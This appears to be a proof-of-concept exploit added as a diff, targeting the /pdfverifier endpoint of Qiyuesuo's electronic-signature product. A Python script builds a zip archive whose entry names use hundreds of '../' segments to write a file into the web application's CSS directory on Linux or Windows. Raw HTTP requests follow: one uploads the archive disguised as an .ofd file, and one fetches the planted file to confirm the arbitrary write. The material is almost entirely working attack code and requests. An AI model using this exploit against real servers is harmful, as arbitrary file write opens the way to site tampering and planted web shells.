@@ -1,0 +1,33 @@
+import zipfile
+from base64 import b64encode
+import tempfile
+
+with tempfile.NamedTemporaryFile(suffix='.zip') as tmp_zip:
+    with zipfile.ZipFile(tmp_zip, 'w') as new_zip:
+        file_name = '8b65bc0880023dc52a55'
+        #Linux
+        new_zip.writestr(
+            f"{'../' * 500}proc/self/cwd/resources/css/{file_name}.css",
+            b"https://www.qiyuesuo.com/more/security/servicepack"
+        )
+        #Windows
+        new_zip.writestr(
+            f"{'../' * 500}qiyuesuo/security/resources/css/{file_name}.css",
+            b"https://www.qiyuesuo.com/more/security/servicepack"
+        )
+
+    tmp_zip.seek(0)
+    print(b64encode(tmp_zip.read()).decode())
+
+
+POST /pdfverifier HTTP/1.1
+Host: 
+Content-Type: multipart/form-data; boundary=f11cab403f27e81fb32bf82855f49809
+
+--f11cab403f27e81fb32bf82855f49809
+Content-Disposition: form-data; name="file"; filename="f11cab403f27e81fb32bf82855f49809.ofd"
+
+{{base64dec(压缩包内容)}}
+--f11cab403f27e81fb32bf82855f49809--
+
+GET /qyswebapp/assets/css/8b65bc0880023dc52a55.css HTTP/1.1
